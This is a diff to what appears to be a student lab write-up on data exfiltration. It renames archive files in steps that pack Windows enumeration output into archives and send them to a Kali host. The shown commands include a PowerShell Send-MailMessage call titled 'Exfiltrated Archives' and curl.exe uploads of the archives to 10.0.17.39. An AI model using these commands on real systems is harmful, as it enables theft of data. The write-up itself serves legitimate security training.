@@ -143,7 +143,7 @@ systeminfo > C:\temp\12_system_info.txt
 ```
 ; enum.ddf
 .OPTION EXPLICIT
-.Set CabinetNameTemplate=enum_output.cab
+.Set CabinetNameTemplate=enum_out.cab
 .Set DiskDirectoryTemplate=C:\temp\archives
 .Set CompressionType=MSZIP
 .Set Cabinet=on
@@ -217,8 +217,8 @@ download -r C:\\temp\\archives /home/champuser/Desktop/
 ```
 ls -la ~/Desktop/
 ```
-Screenshot of downloaded archives:<br>
-<img width="355" height="74" alt="{5B7FE46C-D40D-483B-8ED1-6160B94A3ECA}" src="https://github.com/user-attachments/assets/14c73a8c-c17f-49ae-a43b-84152b06b7b3" />
+Screenshot of downloaded, unzipped archives:<br>
+<img width="355" height="72" alt="image" src="https://github.com/user-attachments/assets/1b6229f3-a2dc-4eb9-bee7-c1f9e4950a63" />
 
 # Task 3: Archive Decompression and Verification
 ### Prerequisite downloads:
@@ -235,8 +235,8 @@ mkdir -p ~/Desktop/tar_output ~/Desktop/7z_output ~/Desktop/pscompress_output ~/
 ```
 cd ~/Desktop
 unzip enum_out_7z.zip -d ~/Desktop/7z_output/
-unzip enum_output_pscompress.zip -d ~/Desktop/pscompress_output/
-cabextract enum_output.cab -d ~/Desktop/cab_output/
+unzip enum_out_pscompress.zip -d ~/Desktop/pscompress_output/
+cabextract enum_out.cab -d ~/Desktop/cab_output/
 tar -xzvf enum_out.tar.gz -C ~/Desktop/tar_output/
 ```
 
@@ -250,8 +250,8 @@ https://github.com/user-attachments/assets/e086b57d-f137-43eb-98a9-56611279a4f2
 ```
 #!/bin/bash
 unzip enum_out_7z.zip -d /home/champuser/Desktop/7z_output/
-unzip enum_output_pscompress.zip -d /home/champuser/Desktop/pscompress_output/
-cabextract enum_output.cab -d /home/champuser/Desktop/cab_output/
+unzip enum_out_pscompress.zip -d /home/champuser/Desktop/pscompress_output/
+cabextract enum_out.cab -d /home/champuser/Desktop/cab_output/
 tar -xzvf enum_out.tar.gz -C /home/champuser/Desktop/tar_output/
 ```
 
@@ -299,7 +299,7 @@ python3 /home/champuser/Desktop/smtp_receiver.py
 On Windows, send the attachments using Powershell's Send-MailMessage<br>
 * You Can run as a one-liner, or you can save it as a `.ps1` file for clarity and reuseability. I did the latter and saved it as `smtp_exfil.ps1`.
 ```
-Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_out.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
 
 ### Demo Video
@@ -323,8 +323,8 @@ uploadserver 8080
 ```
 curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out.tar.gz"
 curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out_7z.zip"
-curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output_pscompress.zip"
-curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output.cab"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out_pscompress.zip"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out.cab"
 ```
 **Verify on Kali that the files land in whatever directory you launched uploadserver from (Desktop):**
 <img width="500" height="190" alt="image" src="https://github.com/user-attachments/assets/659b0119-23a1-4a59-b07c-0d62c7237f74" />
